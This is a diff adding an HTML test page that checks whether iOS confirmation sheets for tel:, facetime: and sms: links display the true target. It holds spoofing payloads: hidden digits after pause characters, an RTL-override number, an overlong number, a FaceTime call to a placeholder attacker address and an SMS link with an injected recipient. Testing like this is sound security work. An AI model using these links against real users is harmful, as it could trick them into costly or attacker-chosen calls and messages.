@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>URI Scheme Confirmation Spoof Tests</title>
+</head>
+<body style="margin:0;font-family:-apple-system,sans-serif;background:#111;color:#eee;padding:18px">
+<h2 style="color:#ff6b6b;margin-top:0">tel: / facetime: / sms: Confirmation Spoof</h2>
+<p style="color:#999;font-size:13px">Tap a button, then <b>READ the confirmation sheet — do NOT press Call</b>. Compare the number iOS <i>shows</i> vs the number actually encoded. A mismatch = spoofing finding. Tap Cancel after each.</p>
+
+<div style="border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:12px">
+<h3 style="margin-top:0;color:#ffd166">A. Pause/wait digit truncation</h3>
+<p style="color:#999;font-size:12px">Encoded dials a hidden suffix after commas (pause). Does the sheet show the full target or truncate to the "safe" prefix?</p>
+<a href="tel:+18002752273,,,,,,900900" style="display:block;padding:11px;background:#e63946;color:#fff;border-radius:8px;text-align:center;text-decoration:none;font-weight:600;margin-bottom:6px;max-width:520px">A1: tel: 1-800-APPLE ,,,,,, 900900</a>
+<a href="tel:+1800CALLME;666777" style="display:block;padding:11px;background:#d62828;color:#fff;border-radius:8px;text-align:center;text-decoration:none;font-weight:600;max-width:520px">A2: tel: +1800CALLME ; 666777 (wait)</a>
+</div>
+
+<div style="border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:12px">
+<h3 style="margin-top:0;color:#ffd166">B. Unicode / RTL digit spoof</h3>
+<p style="color:#999;font-size:12px">Number uses RTL override or unicode digits. Does the sheet render a different-looking number than what dials?</p>
+<a href="tel:+1\u202E0987654321\u202C" style="display:block;padding:11px;background:#a4161a;color:#fff;border-radius:8px;text-align:center;text-decoration:none;font-weight:600;margin-bottom:6px;max-width:520px" id="b1">B1: tel: RTL-override number</a>
+<a href="tel:&#x0660;&#x0661;&#x0662;&#x0663;&#x0664;&#x0665;" style="display:block;padding:11px;background:#6a040f;color:#fff;border-radius:8px;text-align:center;text-decoration:none;font-weight:600;max-width:520px">B2: tel: Arabic-Indic digits ٠١٢٣٤٥</a>
+</div>
+
+<div style="border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:12px">
+<h3 style="margin-top:0;color:#ffd166">C. Long-number overflow</h3>
+<p style="color:#999;font-size:12px">Very long number. Does the real target scroll off / get truncated in the sheet so only a benign prefix shows?</p>
+<a href="tel:+18002752273000000000000000000000000000000000000000000900900" style="display:block;padding:11px;background:#5a0a0a;color:#fff;border-radius:8px;text-align:center;text-decoration:none;font-weight:600;max-width:520px">C1: tel: very long number</a>
+</div>
+
+<div style="border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:12px">
+<h3 style="margin-top:0;color:#ffd166">D. FaceTime target spoof</h3>
+<p style="color:#999;font-size:12px">facetime: to an email/number. Does the sheet clearly show the real callee?</p>
+<a href="facetime:attacker@evil.example" style="display:block;padding:11px;background:#370617;color:#fff;border-radius:8px;text-align:center;text-decoration:none;font-weight:600;margin-bottom:6px;max-width:520px">D1: facetime: attacker@evil.example</a>
+<a href="facetime-audio:+18002752273,,,,999888" style="display:block;padding:11px;background:#240046;color:#fff;border-radius:8px;text-align:center;text-decoration:none;font-weight:600;max-width:520px">D2: facetime-audio: prefix + pause suffix</a>
+</div>
+
+<div style="border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:12px">
+<h3 style="margin-top:0;color:#ffd166">E. SMS recipient/body injection</h3>
+<p style="color:#999;font-size:12px">sms: with crafted recipient + body. Does the compose sheet show the real recipient?</p>
+<a href="sms:+18002752273,+19999999999?&body=Prewritten%20message" style="display:block;padding:11px;background:#1a1a2e;color:#fff;border-radius:8px;text-align:center;text-decoration:none;font-weight:600;max-width:520px">E1: sms: multi-recipient + body</a>
+</div>
+
+<div style="border:1px solid #444;border-radius:8px;padding:14px;background:#1a1a2e">
+<h4 style="margin-top:0;color:#aaa">For EACH: screenshot the confirmation sheet. Compare:</h4>
+<ul style="color:#888;font-size:13px;line-height:1.7">
+<li>What number/callee does iOS <b>show</b>?</li>
+<li>Is the hidden suffix (after , or ;) hidden from view?</li>
+<li>Does RTL/unicode make it read as a different number?</li>
+<li>Finding = displayed target differs from what would actually dial/text.</li>
+</ul>
+<p style="color:#e63946;font-size:12px"><b>Do not press Call/Send.</b> Just read + Cancel.</p>
+</div>
+
+<script>
+// fix RTL href that HTML attribute parsing may mangle
+document.getElementById('b1').setAttribute('href','tel:+1\u202E0987654321\u202C');
+</script>
+</body>
+</html>
